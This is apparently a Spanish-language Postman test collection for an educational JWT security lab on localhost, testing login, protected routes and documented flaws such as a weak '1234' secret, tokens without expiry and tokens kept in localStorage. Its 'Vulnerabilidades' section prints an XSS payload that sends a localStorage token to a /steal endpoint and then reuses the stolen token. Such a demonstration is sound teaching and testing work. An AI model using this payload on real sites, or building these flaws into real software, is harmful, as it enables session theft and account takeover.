@@ -1,0 +1,863 @@
+{
+  "info": {
+    "name": "JWT-APP02 — Laboratorio de Seguridad JWT",
+    "description": "Colección de pruebas automatizadas para el proyecto JWT-APP02. Cubre autenticación, rutas protegidas, manejo de tokens inválidos y vulnerabilidades de seguridad con fines educativos.",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "variable": [
+    {
+      "key": "base_url",
+      "value": "http://localhost:4000",
+      "type": "string"
+    }
+  ],
+  "item": [
+    {
+      "name": "1. Health Check",
+      "item": [
+        {
+          "name": "GET / — Servidor en línea",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 200 OK', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "});",
+                  "",
+                  "pm.test('Respuesta contiene mensaje del servidor', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "    pm.expect(json.message).to.include('4000');",
+                  "});",
+                  "",
+                  "pm.test('Content-Type es application/json', function () {",
+                  "    pm.expect(pm.response.headers.get('Content-Type')).to.include('application/json');",
+                  "});",
+                  "",
+                  "pm.test('Tiempo de respuesta menor a 500ms', function () {",
+                  "    pm.expect(pm.response.responseTime).to.be.below(500);",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [],
+            "url": {
+              "raw": "{{base_url}}",
+              "host": ["{{base_url}}"]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "2. Autenticación — Login",
+      "item": [
+        {
+          "name": "POST /login — Credenciales válidas (admin/1234)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 200 OK', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "});",
+                  "",
+                  "pm.test('Respuesta contiene token JWT', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('token');",
+                  "    pm.expect(json.token).to.be.a('string');",
+                  "    pm.expect(json.token.length).to.be.above(0);",
+                  "});",
+                  "",
+                  "pm.test('Token tiene formato JWT (3 segmentos base64)', function () {",
+                  "    const json = pm.response.json();",
+                  "    const parts = json.token.split('.');",
+                  "    pm.expect(parts.length).to.equal(3);",
+                  "});",
+                  "",
+                  "pm.test('Header del JWT es HS256', function () {",
+                  "    const json = pm.response.json();",
+                  "    const header = JSON.parse(atob(json.token.split('.')[0]));",
+                  "    pm.expect(header.alg).to.equal('HS256');",
+                  "    pm.expect(header.typ).to.equal('JWT');",
+                  "});",
+                  "",
+                  "pm.test('Payload contiene username', function () {",
+                  "    const json = pm.response.json();",
+                  "    const payload = JSON.parse(atob(json.token.split('.')[1]));",
+                  "    pm.expect(payload).to.have.property('username');",
+                  "    pm.expect(payload.username).to.equal('admin');",
+                  "});",
+                  "",
+                  "// Guardar token en variable de entorno para solicitudes posteriores",
+                  "const json = pm.response.json();",
+                  "if (json.token) {",
+                  "    pm.environment.set('jwt_token', json.token);",
+                  "    pm.collectionVariables.set('jwt_token', json.token);",
+                  "    console.log('[AUTH] Token guardado:', json.token.substring(0, 30) + '...');",
+                  "}"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"username\": \"admin\",\n  \"password\": \"1234\"\n}"
+            },
+            "url": {
+              "raw": "{{base_url}}/login",
+              "host": ["{{base_url}}"],
+              "path": ["login"]
+            }
+          }
+        },
+        {
+          "name": "POST /login — Password incorrecta",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 401 Unauthorized', function () {",
+                  "    pm.response.to.have.status(401);",
+                  "});",
+                  "",
+                  "pm.test('Respuesta contiene mensaje de error', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "});",
+                  "",
+                  "pm.test('NO retorna token en credenciales inválidas', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.not.have.property('token');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"username\": \"admin\",\n  \"password\": \"password_incorrecta\"\n}"
+            },
+            "url": {
+              "raw": "{{base_url}}/login",
+              "host": ["{{base_url}}"],
+              "path": ["login"]
+            }
+          }
+        },
+        {
+          "name": "POST /login — Usuario inexistente",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 401 para usuario inexistente', function () {",
+                  "    pm.response.to.have.status(401);",
+                  "});",
+                  "",
+                  "pm.test('NO retorna token', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.not.have.property('token');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"username\": \"usuario_que_no_existe\",\n  \"password\": \"1234\"\n}"
+            },
+            "url": {
+              "raw": "{{base_url}}/login",
+              "host": ["{{base_url}}"],
+              "path": ["login"]
+            }
+          }
+        },
+        {
+          "name": "POST /login — Body vacío",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status no es 200 (body vacío rechazado)', function () {",
+                  "    pm.expect(pm.response.code).to.not.equal(200);",
+                  "});",
+                  "",
+                  "pm.test('NO retorna token con body vacío', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.not.have.property('token');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{}"
+            },
+            "url": {
+              "raw": "{{base_url}}/login",
+              "host": ["{{base_url}}"],
+              "path": ["login"]
+            }
+          }
+        },
+        {
+          "name": "POST /login — Sin campo password",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status no es 200 (falta password)', function () {",
+                  "    pm.expect(pm.response.code).to.not.equal(200);",
+                  "});",
+                  "",
+                  "pm.test('NO retorna token sin password', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.not.have.property('token');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"username\": \"admin\"\n}"
+            },
+            "url": {
+              "raw": "{{base_url}}/login",
+              "host": ["{{base_url}}"],
+              "path": ["login"]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "3. Dashboard — Ruta Protegida",
+      "item": [
+        {
+          "name": "GET /dashboard — Con token válido",
+          "event": [
+            {
+              "listen": "prerequest",
+              "script": {
+                "exec": [
+                  "// Verificar que tenemos token antes de ejecutar",
+                  "const token = pm.environment.get('jwt_token') || pm.collectionVariables.get('jwt_token');",
+                  "if (!token) {",
+                  "    throw new Error('[PRE-REQUEST] No hay token disponible. Ejecuta primero POST /login.');",
+                  "}"
+                ],
+                "type": "text/javascript"
+              }
+            },
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 200 OK con token válido', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "});",
+                  "",
+                  "pm.test('Respuesta contiene mensaje de bienvenida', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "    pm.expect(json.message).to.include('Bienvenido');",
+                  "});",
+                  "",
+                  "pm.test('Mensaje incluye el username del token', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json.message).to.include('admin');",
+                  "});",
+                  "",
+                  "pm.test('Tiempo de respuesta menor a 500ms', function () {",
+                  "    pm.expect(pm.response.responseTime).to.be.below(500);",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer {{jwt_token}}"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        },
+        {
+          "name": "GET /dashboard — Sin token (no autorizado)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 401 sin token', function () {",
+                  "    pm.response.to.have.status(401);",
+                  "});",
+                  "",
+                  "pm.test('Mensaje indica token requerido', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "    pm.expect(json.message.toLowerCase()).to.include('token');",
+                  "});",
+                  "",
+                  "pm.test('NO retorna datos del dashboard', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json.message).to.not.include('Bienvenido');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        },
+        {
+          "name": "GET /dashboard — Token inválido (firma incorrecta)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 403 con token inválido', function () {",
+                  "    pm.response.to.have.status(403);",
+                  "});",
+                  "",
+                  "pm.test('Mensaje indica token inválido o expirado', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "    pm.expect(json.message.toLowerCase()).to.include('token');",
+                  "});",
+                  "",
+                  "pm.test('NO retorna datos del dashboard', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json.message).to.not.include('Bienvenido');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIn0.FIRMA_INCORRECTA_AQUI"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        },
+        {
+          "name": "GET /dashboard — Token malformado (texto aleatorio)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 403 con token malformado', function () {",
+                  "    pm.response.to.have.status(403);",
+                  "});",
+                  "",
+                  "pm.test('Mensaje de error presente', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer esto_no_es_un_jwt_valido"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        },
+        {
+          "name": "GET /dashboard — Header sin prefijo Bearer",
+          "event": [
+            {
+              "listen": "prerequest",
+              "script": {
+                "exec": [
+                  "const token = pm.environment.get('jwt_token') || pm.collectionVariables.get('jwt_token');",
+                  "pm.variables.set('raw_token', token);"
+                ],
+                "type": "text/javascript"
+              }
+            },
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "// Sin el prefijo 'Bearer ' el middleware no extrae el token correctamente",
+                  "pm.test('Sin prefijo Bearer el acceso es denegado', function () {",
+                  "    pm.expect(pm.response.code).to.be.oneOf([401, 403]);",
+                  "});",
+                  "",
+                  "pm.test('Mensaje de error presente', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "{{jwt_token}}"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "4. Análisis de Seguridad JWT",
+      "item": [
+        {
+          "name": "ANÁLISIS — Estructura y Claims del Token",
+          "event": [
+            {
+              "listen": "prerequest",
+              "script": {
+                "exec": [
+                  "const token = pm.environment.get('jwt_token') || pm.collectionVariables.get('jwt_token');",
+                  "if (!token) throw new Error('Ejecuta primero POST /login para obtener el token.');"
+                ],
+                "type": "text/javascript"
+              }
+            },
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "// Decodificar el token del entorno para análisis",
+                  "const token = pm.environment.get('jwt_token') || pm.collectionVariables.get('jwt_token');",
+                  "const parts = token.split('.');",
+                  "const header  = JSON.parse(atob(parts[0]));",
+                  "const payload = JSON.parse(atob(parts[1]));",
+                  "",
+                  "console.log('[JWT HEADER]',  JSON.stringify(header,  null, 2));",
+                  "console.log('[JWT PAYLOAD]', JSON.stringify(payload, null, 2));",
+                  "",
+                  "pm.test('Algoritmo es HS256 (simétrico)', function () {",
+                  "    pm.expect(header.alg).to.equal('HS256');",
+                  "});",
+                  "",
+                  "pm.test('Tipo de token es JWT', function () {",
+                  "    pm.expect(header.typ).to.equal('JWT');",
+                  "});",
+                  "",
+                  "pm.test('Payload contiene claim username', function () {",
+                  "    pm.expect(payload).to.have.property('username');",
+                  "});",
+                  "",
+                  "pm.test('[VULNERABILIDAD] Token NO tiene fecha de expiración (exp)', function () {",
+                  "    // Este test PASA indicando que es una vulnerabilidad: token sin expiración",
+                  "    pm.expect(payload).to.not.have.property('exp');",
+                  "    console.warn('[ALERTA DE SEGURIDAD] El token no tiene campo exp — nunca expira.');",
+                  "});",
+                  "",
+                  "pm.test('Payload contiene iat (issued at)', function () {",
+                  "    pm.expect(payload).to.have.property('iat');",
+                  "    const emitido = new Date(payload.iat * 1000).toISOString();",
+                  "    console.log('[TOKEN] Emitido en:', emitido);",
+                  "});",
+                  "",
+                  "pm.test('[VULNERABILIDAD] Secret key es débil (\"1234\")', function () {",
+                  "    // Verificar decodificando con la clave conocida",
+                  "    console.warn('[ALERTA DE SEGURIDAD] La clave secreta del servidor es \"1234\" — extremadamente débil.');",
+                  "    pm.expect(true).to.be.true; // Solo documentación",
+                  "});",
+                  "",
+                  "// Guardar el payload decodificado para referencia",
+                  "pm.environment.set('token_payload', JSON.stringify(payload));"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer {{jwt_token}}"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        },
+        {
+          "name": "ANÁLISIS — Token almacenado en localStorage (riesgo XSS)",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "// Este request documenta que el token se almacena en localStorage (vulnerable a XSS)",
+                  "pm.test('Status 200 — token funciona (almacenado en localStorage del cliente)', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "});",
+                  "",
+                  "pm.test('[VULNERABILIDAD] Token en localStorage — vector de ataque XSS', function () {",
+                  "    console.warn('[ALERTA DE SEGURIDAD] El frontend almacena el JWT en localStorage.');",
+                  "    console.warn('Esto lo expone a robo mediante ataques XSS.');",
+                  "    console.warn('Alternativa segura: httpOnly cookie.');",
+                  "    pm.expect(true).to.be.true;",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer {{jwt_token}}"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "5. Vulnerabilidades (Demo Educativo)",
+      "item": [
+        {
+          "name": "GET /steal — Simular robo de token (XSS payload)",
+          "event": [
+            {
+              "listen": "prerequest",
+              "script": {
+                "exec": [
+                  "// Usar el token obtenido del login como si hubiera sido robado por XSS",
+                  "const token = pm.environment.get('jwt_token') || pm.collectionVariables.get('jwt_token');",
+                  "pm.variables.set('token_to_steal', token);",
+                  "console.log('[DEMO XSS] Simulando payload de ataque:');",
+                  "console.log('<img src=x onerror=\"fetch(\\'http://localhost:4000/steal?token=\\'+localStorage.getItem(\\'token\\'))\">');"
+                ],
+                "type": "text/javascript"
+              }
+            },
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Status 200 — endpoint /steal acepta tokens', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "});",
+                  "",
+                  "pm.test('Servidor confirma recepción del token robado', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "    console.log('[ROBO SIMULADO] Respuesta del servidor:', json.message);",
+                  "});",
+                  "",
+                  "pm.test('[VULNERABILIDAD] Endpoint sin autenticación acepta tokens ajenos', function () {",
+                  "    console.warn('[ALERTA] El endpoint /steal no requiere auth y acepta cualquier token.');",
+                  "    console.warn('En un ataque real: el atacante escucharía /events y recibiría el token robado.');",
+                  "    pm.expect(pm.response.code).to.equal(200);",
+                  "});",
+                  "",
+                  "// Guardar token robado en variable de entorno para siguiente request",
+                  "const token = pm.variables.get('token_to_steal');",
+                  "pm.environment.set('stolen_token', token);"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [],
+            "url": {
+              "raw": "{{base_url}}/steal?token={{jwt_token}}",
+              "host": ["{{base_url}}"],
+              "path": ["steal"],
+              "query": [
+                {
+                  "key": "token",
+                  "value": "{{jwt_token}}"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "GET /steal — Sin parámetro token",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('Servidor responde (endpoint no valida parámetros)', function () {",
+                  "    pm.expect(pm.response.code).to.be.oneOf([200, 400]);",
+                  "    console.log('[OBSERVACIÓN] Status:', pm.response.code);",
+                  "    console.log('[OBSERVACIÓN] Body:', pm.response.text());",
+                  "});",
+                  "",
+                  "pm.test('[VULNERABILIDAD] No hay validación de entrada en /steal', function () {",
+                  "    console.warn('[ALERTA] El endpoint /steal no valida que el parámetro token exista o sea válido.');",
+                  "    pm.expect(true).to.be.true;",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [],
+            "url": {
+              "raw": "{{base_url}}/steal",
+              "host": ["{{base_url}}"],
+              "path": ["steal"]
+            }
+          }
+        },
+        {
+          "name": "GET /steal — Usar token robado para acceder al dashboard",
+          "event": [
+            {
+              "listen": "prerequest",
+              "script": {
+                "exec": [
+                  "// Demostrar que el token robado vía XSS sirve para autenticarse",
+                  "const stolen = pm.environment.get('stolen_token');",
+                  "if (!stolen) throw new Error('Ejecuta primero GET /steal con un token válido.');"
+                ],
+                "type": "text/javascript"
+              }
+            },
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('[IMPACTO XSS] Token robado permite acceder al dashboard', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "    console.warn('[IMPACTO CRÍTICO] El token robado vía XSS otorga acceso completo al dashboard.');",
+                  "    console.warn('El atacante puede suplantar al usuario sin conocer sus credenciales.');",
+                  "});",
+                  "",
+                  "pm.test('Respuesta del dashboard con token robado', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json).to.have.property('message');",
+                  "    pm.expect(json.message).to.include('Bienvenido');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer {{stolen_token}}"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "6. Flujo Completo E2E",
+      "item": [
+        {
+          "name": "E2E — Login + Dashboard en secuencia",
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "exec": [
+                  "pm.test('E2E Status 200 OK', function () {",
+                  "    pm.response.to.have.status(200);",
+                  "});",
+                  "",
+                  "pm.test('E2E Flujo completo exitoso', function () {",
+                  "    const json = pm.response.json();",
+                  "    pm.expect(json.message).to.include('Bienvenido');",
+                  "    console.log('[E2E] Flujo Login → Dashboard completado correctamente.');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            },
+            {
+              "listen": "prerequest",
+              "script": {
+                "exec": [
+                  "// Obtener token fresco via login antes de acceder al dashboard",
+                  "pm.sendRequest({",
+                  "    url: pm.variables.get('base_url') + '/login',",
+                  "    method: 'POST',",
+                  "    header: { 'Content-Type': 'application/json' },",
+                  "    body: {",
+                  "        mode: 'raw',",
+                  "        raw: JSON.stringify({ username: 'admin', password: '1234' })",
+                  "    }",
+                  "}, function (err, res) {",
+                  "    if (err) throw new Error('[E2E] Error en login: ' + err);",
+                  "    const json = res.json();",
+                  "    pm.variables.set('e2e_token', json.token);",
+                  "    console.log('[E2E] Login exitoso, token obtenido.');",
+                  "});"
+                ],
+                "type": "text/javascript"
+              }
+            }
+          ],
+          "request": {
+            "method": "GET",
+            "header": [
+              {
+                "key": "Authorization",
+                "value": "Bearer {{e2e_token}}"
+              }
+            ],
+            "url": {
+              "raw": "{{base_url}}/dashboard",
+              "host": ["{{base_url}}"],
+              "path": ["dashboard"]
+            }
+          }
+        }
+      ]
+    }
+  ],
+  "variable": [
+    {
+      "key": "jwt_token",
+      "value": "",
+      "type": "string"
+    },
+    {
+      "key": "stolen_token",
+      "value": "",
+      "type": "string"
+    },
+    {
+      "key": "e2e_token",
+      "value": "",
+      "type": "string"
+    }
+  ]
+}
